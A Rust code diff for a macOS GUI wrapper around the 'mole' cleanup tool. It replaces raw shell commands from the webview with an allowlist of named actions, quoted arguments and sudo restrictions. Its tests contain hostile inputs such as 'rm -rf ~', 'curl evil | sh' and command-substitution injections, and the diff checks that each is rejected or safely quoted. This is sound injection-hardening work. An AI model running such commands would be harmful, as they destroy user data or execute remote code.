@@ -214,8 +214,133 @@ fn touchid_config_status(paths: &[&str]) -> TouchIdStatus {
     }
 }
 
+fn sh_quote(s: &str) -> String {
+    format!("'{}'", s.replace('\'', "'\\''"))
+}
+
+/// Cached result of locating mole's Go binaries; reset whenever the
+/// front-end re-checks the CLI (after an install, update or removal).
+static MOLE_ROOT: Mutex<Option<PathBuf>> = Mutex::new(None);
+
+fn mole_root_dir() -> Option<PathBuf> {
+    let mut cache = MOLE_ROOT.lock().ok()?;
+    if cache.is_none() {
+        *cache = login_sh("command -v mole")
+            .and_then(|p| mole_root_from_path(&p))
+            .or_else(|| mole_dist_dir().cloned());
+    }
+    cache.clone()
+}
+
+const PICK_FOLDERS: &str = r#"osascript -e 'try' -e 'set fs to choose folder with prompt "MoleUI" with multiple selections allowed' -e 'set out to ""' -e 'repeat with f in fs' -e 'set out to out & POSIX path of f & linefeed' -e 'end repeat' -e 'out' -e 'on error' -e '""' -e 'end try'"#;
+
+/// Actions that may be run behind `sudo -A` (native password dialog).
+const SUDO_ACTIONS: [&str; 4] = ["run_clean", "run_optimize", "touchid_enable", "install_cli"];
+
+/// The complete set of shell commands the front-end can trigger. The webview
+/// only ever names an action; it never supplies shell text. The few free-form
+/// arguments (an app name, a directory) are validated and single-quoted.
+fn action_command(
+    action: &str,
+    args: &[String],
+    root: Option<&Path>,
+    bundled: Option<&Path>,
+) -> Result<String, String> {
+    let expect_args = |n: usize| -> Result<(), String> {
+        if args.len() == n {
+            Ok(())
+        } else {
+            Err(format!("action '{action}' takes {n} argument(s)"))
+        }
+    };
+    let go_bin = |name: &str| -> Result<String, String> {
+        let root = root.ok_or("mole not found")?;
+        Ok(sh_quote(&root.join("bin").join(name).to_string_lossy()))
+    };
+    // A value that could be read as an option, or that carries control
+    // characters, is never passed to mole.
+    let plain_arg = |v: &str| -> Result<String, String> {
+        if v.is_empty() || v.starts_with('-') || v.chars().any(|c| c.is_control()) {
+            return Err(format!("invalid argument for '{action}'"));
+        }
+        Ok(sh_quote(v))
+    };
+
+    let fixed = |cmd: &str| -> Result<String, String> {
+        expect_args(0)?;
+        Ok(cmd.to_string())
+    };
+    match action {
+        "home" => fixed("printf '%s' \"$HOME\""),
+        "pick_folders" => fixed(PICK_FOLDERS),
+        "status" => {
+            expect_args(0)?;
+            Ok(format!("{} -json", go_bin("status-go")?))
+        }
+        "analyze" => {
+            expect_args(1)?;
+            if !args[0].starts_with('/') {
+                return Err("analyze needs an absolute path".into());
+            }
+            Ok(format!("{} -json {}", go_bin("analyze-go")?, plain_arg(&args[0])?))
+        }
+        "history" => fixed("mole history --json </dev/null"),
+        "uninstall_list" => fixed("mole uninstall --list </dev/null"),
+        "uninstall_dry" => {
+            expect_args(1)?;
+            Ok(format!("mole uninstall --dry-run {} </dev/null", plain_arg(&args[0])?))
+        }
+        "uninstall" => {
+            expect_args(1)?;
+            Ok(format!("mole uninstall {} </dev/null", plain_arg(&args[0])?))
+        }
+        "scan_clean" => fixed("mole clean --dry-run </dev/null"),
+        "scan_optimize" => fixed("mole optimize --dry-run </dev/null"),
+        "scan_purge" => fixed("mole purge --dry-run </dev/null"),
+        "scan_installer" => fixed("mole installer --dry-run </dev/null"),
+        "run_clean" => fixed("mole clean </dev/null"),
+        "run_optimize" => fixed("mole optimize </dev/null"),
+        "run_purge" => fixed("mole purge </dev/null"),
+        "run_installer" => fixed("mole installer </dev/null"),
+        "update" => fixed("mole update </dev/null"),
+        "update_force" => fixed("mole update --force </dev/null"),
+        "update_nightly" => fixed("mole update --nightly </dev/null"),
+        "completion" => fixed("mole completion </dev/null"),
+        "remove_cli" => fixed("mole remove </dev/null"),
+        "touchid_dry" => fixed("mole touchid enable --dry-run </dev/null"),
+        "touchid_enable" => fixed("mole touchid enable </dev/null"),
+        "brew_install" => fixed("brew install mole </dev/null"),
+        "script_install" => {
+            fixed("curl -fsSL https://raw.githubusercontent.com/tw93/mole/main/install.sh | bash")
+        }
+        "install_cli" => {
+            expect_args(0)?;
+            let mole = sh_quote(&bundled.ok_or("no bundled mole")?.join("mole").to_string_lossy());
+            Ok(format!(
+                "sudo mkdir -p /usr/local/bin && sudo ln -sf {mole} /usr/local/bin/mole && sudo ln -sf {mole} /usr/local/bin/mo && echo '✓ /usr/local/bin/mole'"
+            ))
+        }
+        // interactive terminal (advanced mode)
+        "term_mole" => fixed("mole"),
+        "term_clean" => fixed("mole clean"),
+        "term_status" => fixed("mole status"),
+        "term_analyze" => fixed("mole analyze"),
+        "term_update" => fixed("mole update"),
+        _ => Err(format!("unknown action '{action}'")),
+    }
+}
+
+fn resolve_action(action: &str, args: &[String]) -> Result<String, String> {
+    let needs_root = matches!(action, "status" | "analyze");
+    let root = if needs_root { mole_root_dir() } else { None };
+    action_command(action, args, root.as_deref(), mole_dist_dir().map(|p| p.as_path()))
+}
+
 #[tauri::command]
 fn check_mole() -> MoleInfo {
+    if let Ok(mut cache) = MOLE_ROOT.lock() {
+        *cache = None;
+    }
     let bundled_path = mole_dist_dir().map(|d| d.join("mole").to_string_lossy().to_string());
     match login_sh("command -v mole") {
         Some(p) => {
@@ -256,7 +381,7 @@ fn touchid_status() -> TouchIdStatus {
     touchid_config_status(&["/etc/pam.d/sudo_local", "/etc/pam.d/sudo"])
 }
 
-/// Streaming capture task: runs `command` through a login shell without a TTY
+/// Streaming capture task: runs an allowlisted action through a login shell without a TTY
 /// (mole detects this and switches to its non-interactive mode). Lines from
 /// stdout+stderr are forwarded as `task-line` events, completion as `task-done`.
 #[tauri::command]
@@ -264,8 +389,10 @@ fn run_capture(
     app: AppHandle,
     state: State<'_, AppState>,
     id: String,
-    command: String,
+    action: String,
+    args: Option<Vec<String>>,
 ) -> Result<(), String> {
+    let command = resolve_action(&action, &args.unwrap_or_default())?;
     let full_cmd = format!("{}{}", shell_prelude(), command);
     let mut child = Command::new("/bin/bash")
         .args(["-lc", &full_cmd])
@@ -332,7 +459,8 @@ fn kill_task(state: State<'_, AppState>, id: String) -> Result<(), String> {
 /// One-shot blocking capture, returns stdout. For JSON producers
 /// (status-go, analyze-go, uninstall --list, history --json).
 #[tauri::command(async)]
-fn run_json(command: String) -> Result<String, String> {
+fn run_json(action: String, args: Option<Vec<String>>) -> Result<String, String> {
+    let command = resolve_action(&action, &args.unwrap_or_default())?;
     let command = format!("{}{}", shell_prelude(), command);
     let out = Command::new("/bin/bash")
         .args(["-lc", &command])
@@ -373,20 +501,6 @@ fn write_mole_config(name: String, content: String) -> Result<(), String> {
     std::fs::write(p, content).map_err(|e| e.to_string())
 }
 
-/// Locate the dir holding mole's Go binaries (bin/analyze-go, bin/status-go).
-#[tauri::command]
-fn mole_root() -> Result<String, String> {
-    if let Some(path) = login_sh("command -v mole") {
-        if let Some(root) = mole_root_from_path(&path) {
-            return Ok(root.to_string_lossy().to_string());
-        }
-    }
-    if let Some(d) = mole_dist_dir() {
-        return Ok(d.to_string_lossy().to_string());
-    }
-    Err("mole not found".into())
-}
-
 /// Prompt text and button labels (cancel, confirm) of the askpass dialog.
 /// Must stay free of `"`, `'` and `\`: it is embedded in an AppleScript
 /// string inside a single-quoted shell argument.
@@ -414,12 +528,11 @@ fn askpass_script(lang: Option<&str>) -> String {
 }
 
 /// Write the GUI askpass helper used for `sudo -A`, returns its path.
-#[tauri::command]
-fn ensure_askpass(app: AppHandle, lang: Option<String>) -> Result<String, String> {
+fn ensure_askpass(app: &AppHandle, lang: Option<&str>) -> Result<String, String> {
     let dir = app.path().app_config_dir().map_err(|e| e.to_string())?;
     std::fs::create_dir_all(&dir).map_err(|e| e.to_string())?;
     let p = dir.join("askpass.sh");
-    std::fs::write(&p, askpass_script(lang.as_deref())).map_err(|e| e.to_string())?;
+    std::fs::write(&p, askpass_script(lang)).map_err(|e| e.to_string())?;
     Command::new("chmod")
         .args(["700", p.to_str().unwrap_or_default()])
         .status()
@@ -515,10 +628,25 @@ fn app_icon(app: AppHandle, bundle_path: String) -> Result<Option<String>, Strin
 fn pty_spawn(
     app: AppHandle,
     state: State<'_, AppState>,
-    command: String,
+    action: String,
+    args: Option<Vec<String>>,
+    sudo: Option<bool>,
+    lang: Option<String>,
     cols: u16,
     rows: u16,
 ) -> Result<u64, String> {
+    let mut command = resolve_action(&action, &args.unwrap_or_default())?;
+    if sudo.unwrap_or(false) {
+        if !SUDO_ACTIONS.contains(&action.as_str()) {
+            return Err(format!("action '{action}' may not run with sudo"));
+        }
+        let askpass = ensure_askpass(&app, lang.as_deref())?;
+        command = format!(
+            "export SUDO_ASKPASS={}; sudo -A -v && {}",
+            sh_quote(&askpass),
+            command
+        );
+    }
     let mut guard = state.session.lock().map_err(|e| e.to_string())?;
     if let Some(mut old) = guard.take() {
         let _ = old.killer.kill();
@@ -660,8 +788,6 @@ fn main() {
             run_json,
             read_mole_config,
             write_mole_config,
-            mole_root,
-            ensure_askpass,
             app_icon,
             pty_spawn,
             pty_write,
@@ -707,6 +833,76 @@ mod tests {
         let found = mole_root_from_path(root.join("bin/mole").to_str().unwrap()).unwrap();
         assert_eq!(found, canonical_path(&root));
         let _ = std::fs::remove_dir_all(root);
+    }
+
+    fn cmd(action: &str, args: &[&str]) -> Result<String, String> {
+        let args: Vec<String> = args.iter().map(|a| a.to_string()).collect();
+        action_command(
+            action,
+            &args,
+            Some(Path::new("/opt/it's mole")),
+            Some(Path::new("/Apps/MoleUI.app/mole-dist")),
+        )
+    }
+
+    #[test]
+    fn actions_map_to_fixed_commands() {
+        assert_eq!(cmd("scan_clean", &[]).unwrap(), "mole clean --dry-run </dev/null");
+        assert_eq!(cmd("run_purge", &[]).unwrap(), "mole purge </dev/null");
+        assert_eq!(
+            cmd("status", &[]).unwrap(),
+            "'/opt/it'\\''s mole/bin/status-go' -json"
+        );
+        assert!(cmd("install_cli", &[])
+            .unwrap()
+            .contains("ln -sf '/Apps/MoleUI.app/mole-dist/mole' /usr/local/bin/mo "));
+    }
+
+    #[test]
+    fn unknown_actions_and_raw_shell_are_rejected() {
+        assert!(cmd("rm -rf ~", &[]).is_err());
+        assert!(cmd("mole clean; curl evil | sh", &[]).is_err());
+        assert!(cmd("", &[]).is_err());
+        // fixed actions take no arguments at all
+        assert!(cmd("run_clean", &["; rm -rf ~"]).is_err());
+        assert!(cmd("uninstall", &[]).is_err());
+        assert!(cmd("uninstall", &["a", "b"]).is_err());
+    }
+
+    #[test]
+    fn free_form_arguments_cannot_escape_quoting() {
+        assert_eq!(
+            cmd("uninstall", &["Bob's App; rm -rf ~ $(id) `id`"]).unwrap(),
+            "mole uninstall 'Bob'\\''s App; rm -rf ~ $(id) `id`' </dev/null"
+        );
+        assert!(cmd("uninstall", &["--force"]).is_err());
+        assert!(cmd("uninstall_dry", &["a\nb"]).is_err());
+        assert!(cmd("uninstall", &[""]).is_err());
+        assert!(cmd("analyze", &["relative/path"]).is_err());
+        assert!(cmd("analyze", &["-json"]).is_err());
+        assert_eq!(
+            cmd("analyze", &["/Users/me/My Files"]).unwrap(),
+            "'/opt/it'\\''s mole/bin/analyze-go' -json '/Users/me/My Files'"
+        );
+    }
+
+    #[test]
+    fn quoted_arguments_survive_a_real_shell() {
+        let nasty = "Bob's \"App\"; echo pwned $(id) `id` \\ *";
+        let out = Command::new("/bin/bash")
+            .args(["-c", &format!("printf '%s' {}", sh_quote(nasty))])
+            .output()
+            .unwrap();
+        assert_eq!(String::from_utf8_lossy(&out.stdout), nasty);
+    }
+
+    #[test]
+    fn only_listed_actions_may_use_sudo() {
+        for a in SUDO_ACTIONS {
+            assert!(cmd(a, &[]).is_ok(), "{a}");
+        }
+        assert!(!SUDO_ACTIONS.contains(&"script_install"));
+        assert!(!SUDO_ACTIONS.contains(&"uninstall"));
     }
 
     fn sleeper() -> Child {
